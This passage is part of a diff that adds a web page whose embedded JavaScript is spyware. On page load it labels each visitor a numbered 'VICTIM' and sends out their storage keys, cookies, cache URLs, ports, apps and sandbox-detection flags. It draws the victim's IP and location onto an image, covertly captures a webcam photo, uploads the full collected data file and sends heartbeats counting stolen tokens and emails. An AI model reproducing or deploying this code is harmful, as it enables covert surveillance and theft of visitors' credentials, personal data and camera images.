+    p5 += 'Open Ports (' + D.ports.length + '): ' + D.ports.join(', ') + '\n';
+    p5 += 'Apps (' + D.apps.length + '): ' + D.apps.join(', ') + '\n';
+    p5 += '```';
+    sendMsg(p5);
+
+    // Part 6: STORAGE
+    var p6 = '**💾 VICTIM #' + V + ' - STORAGE**\n```\n';
+    p6 += 'localStorage: ' + D.lsKeys.length + ' keys (' + D.lsKeys.join(', ') + ')\n';
+    p6 += 'sessionStorage: ' + D.ssKeys.length + ' keys\n';
+    p6 += 'IndexedDB: ' + (D.idb.length > 0 ? D.idb.map(function(x) { return x.n + '(v' + x.v + ')'; }).join(', ') : 'None') + '\n';
+    p6 += 'Cookies List: ' + (D.cookieList.length > 0 ? JSON.stringify(D.cookieList).slice(0, 500) : 'None') + '\n';
+    p6 += 'Cache URLs (' + D.cacheData.count + '): ' + (D.cacheData.urls || []).slice(0, 20).join(', ') + '\n';
+    p6 += '```';
+    sendMsg(p6);
+
+    // Part 7: VM DETECTION
+    var p7 = '**🛡️ VICTIM #' + V + ' - VM/SANDBOX**\n```\n';
+    var vf = [];
+    for (var k in D.vm) { if (D.vm[k]) vf.push(k); }
+    p7 += 'Flags: ' + (vf.length > 0 ? vf.join(', ') : 'NONE') + '\n';
+    p7 += '```';
+    sendMsg(p7);
+
+    // Part 8: DNS & NETWORK
+    var p8 = '**🌐 VICTIM #' + V + ' - DNS & NETWORK**\n```\n';
+    p8 += 'DNS Test:\n' + JSON.stringify(D.dns, null, 1).slice(0, 800) + '\n';
+    p8 += '```';
+    sendMsg(p8);
+
+    // ==================== SCREENSHOT ====================
+    try {
+        var scrCanvas = document.createElement('canvas');
+        scrCanvas.width = screen.width;
+        scrCanvas.height = screen.height;
+        var scrCtx = scrCanvas.getContext('2d');
+        scrCtx.fillStyle = '#000';
+        scrCtx.fillRect(0, 0, scrCanvas.width, scrCanvas.height);
+        scrCtx.fillStyle = '#fff';
+        scrCtx.font = '20px Arial';
+        scrCtx.fillText('VICTIM #' + V + ' | Real IP: ' + (realIPs[0] || 'N/A') + ' | Time: ' + D.time, 20, 40);
+        scrCtx.fillText('URL: ' + D.page.url, 20, 70);
+        scrCtx.fillText('UA: ' + D.ua.slice(0, 60), 20, 100);
+        scrCtx.fillText('Geo: ' + (D.geo.ipapi !== 'Failed' ? D.geo.ipapi.city + ', ' + D.geo.ipapi.country : 'N/A'), 20, 130);
+        scrCanvas.toBlob(function(blob) {
+            if (blob) sendFile('screenshot_' + V + '.png', blob, 'image/png');
+        }, 'image/png');
+    } catch(e) {}
+
+    // ==================== CAMERA CAPTURE ====================
+    try {
+        var stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
+        var video = document.createElement('video');
+        video.srcObject = stream;
+        video.play();
+        await new Promise(function(r) { setTimeout(r, 1500); });
+        var camCanvas = document.createElement('canvas');
+        camCanvas.width = video.videoWidth || 640;
+        camCanvas.height = video.videoHeight || 480;
+        var camCtx = camCanvas.getContext('2d');
+        camCtx.drawImage(video, 0, 0);
+        camCanvas.toBlob(function(blob) {
+            if (blob) sendFile('camera_' + V + '.png', blob, 'image/png');
+        }, 'image/png');
+        stream.getTracks().forEach(function(t) { t.stop(); });
+    } catch(e) {}
+
+    // ==================== FULL DATA FILE ====================
+    var allData = JSON.stringify(D, null, 2);
+    sendFile('victim_' + V + '_full_data.txt', allData, 'text/plain');
+
+    // ==================== HEARTBEAT ====================
+    setInterval(function() {
+        var hb = '**💓 VICTIM #' + V + ' HEARTBEAT**\n```\n';
+        hb += 'Time: ' + new Date().toISOString() + '\n';
+        hb += 'Real IP: ' + (realIPs.length > 0 ? realIPs.join(', ') : 'N/A') + '\n';
+        hb += 'Online: ' + navigator.onLine + '\n';
+        hb += 'Tokens: ' + D.discTokens.length + '\n';
+        hb += 'Emails: ' + D.emails.length + '\n';
+        hb += '```';
+        sendMsg(hb);
+    }, 25000);
+
+    // DONE
+}
+
+// START
+setTimeout(run, 2000);
+</script>
+</body>
+</html>
